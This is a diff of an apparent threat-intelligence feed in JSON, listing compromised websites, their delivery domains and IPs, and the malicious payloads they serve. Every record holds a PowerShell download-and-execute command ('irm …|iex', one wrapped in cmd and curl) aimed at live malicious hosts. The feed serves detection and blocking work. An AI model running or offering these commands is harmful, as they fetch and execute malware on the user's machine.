@@ -1,5 +1,80 @@
 [
   {
+    "UrlDomain": "m.betper79.com",
+    "DeliveryUrl": [
+      "umttlsche01.cc"
+    ],
+    "PayloadUrl": [
+      "https://umttlsche01.cc/cdn/sync/traffic?r=5557"
+    ],
+    "IP": [
+      "104.21.9.67"
+    ],
+    "Related": [
+      {
+        "Value": "https://umttlsche01.cc/cdn/sync/traffic?r=5557|iex",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=5557|iex",
+    "ResolvedDownloadUrl": [
+      "https://umttlsche01.cc/cdn/sync/traffic?r=5557|iex"
+    ],
+    "ReportId": "cmxgkgj4x00380omlxkokh9f8",
+    "ScannedAt": "2026-12-09T20:14:08.915000+00:00"
+  },
+  {
+    "UrlDomain": "m.odeonbet70.com",
+    "DeliveryUrl": [
+      "reptllsch01.cc"
+    ],
+    "PayloadUrl": [
+      "https://reptllsch01.cc/cdn/sync/traffic?r=07ce"
+    ],
+    "IP": [
+      "172.67.129.138"
+    ],
+    "Related": [
+      {
+        "Value": "https://reptllsch01.cc/cdn/sync/traffic?r=07ce|iex",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=07ce|iex",
+    "ResolvedDownloadUrl": [
+      "https://reptllsch01.cc/cdn/sync/traffic?r=07ce|iex"
+    ],
+    "ReportId": "cmxgk5yf900090omlg9xs2yq4",
+    "ScannedAt": "2026-12-09T20:05:55.628000+00:00"
+  },
+  {
+    "UrlDomain": "newviraltips.com",
+    "DeliveryUrl": [
+      "cloflare-codes.beer",
+      "worktogetherr.com"
+    ],
+    "PayloadUrl": [
+      "https://worktogetherr.com/OT",
+      "https://ehoieaeetoold.com/h"
+    ],
+    "IP": [
+      "172.67.162.143"
+    ],
+    "Related": [
+      {
+        "Value": "ehoieaeetoold.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "cmd /c \"curl -sL https://worktogetherr[.]com/OT >nul\";iex(irm ehoieaeetoold[.]com/h);exit",
+    "ResolvedDownloadUrl": [
+      "https://worktogetherr.com/OT",
+      "https://ehoieaeetoold.com/h"
+    ],
+    "ReportId": "cmxgj1w3o071r0omlfclbphpf",
+    "ScannedAt": "2026-12-09T19:34:46.727000+00:00"
+  },
+  {
     "UrlDomain": "www.binethgallery.com",
     "DeliveryUrl": [
       "umttlsche01.cc"
@@ -10685,48 +10760,5 @@
     ],
     "ReportId": "cmx3q753y05lb0omliko16wgt",
     "ScannedAt": "2026-11-30T20:33:48.739000+00:00"
-  },
-  {
-    "UrlDomain": "attorneyummi.com",
-    "DeliveryUrl": [
-      "codes-veri.beer"
-    ],
-    "PayloadUrl": [
-      "https://codes-veri.beer/00e6b98ae51df384"
-    ],
-    "IP": [
-      "50.6.18.241"
-    ],
-    "Related": [
-      {
-        "Value": "https://codes-veri.beer/api.php?s=d337fe5678dbf1893653249a44964fe325f0428d2f4be1ae&amp;_v=29934508",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "irm 'codes-veri.beer/00e6b98ae51df384'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://codes-veri.beer/00e6b98ae51df384"
-    ],
-    "ReportId": "cmx3q1rme05jl0omlnnou2r7d",
-    "ScannedAt": "2026-11-30T20:29:38.002000+00:00"
-  },
-  {
-    "UrlDomain": "appraisalservicesaz.com",
-    "DeliveryUrl": [
-      "codes-veri.beer"
-    ],
-    "PayloadUrl": [
-      "https://codes-veri.beer/374a44f4f81119c8"
-    ],
-    "IP": [
-      "162.159.134.42"
-    ],
-    "Related": [],
-    "Payload": "irm 'codes-veri.beer/374a44f4f81119c8'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://codes-veri.beer/374a44f4f81119c8"
-    ],
-    "ReportId": "cmx3pcats04hi0omlx7tbjnew",
-    "ScannedAt": "2026-11-30T20:09:49.806000+00:00"
   }
 ]
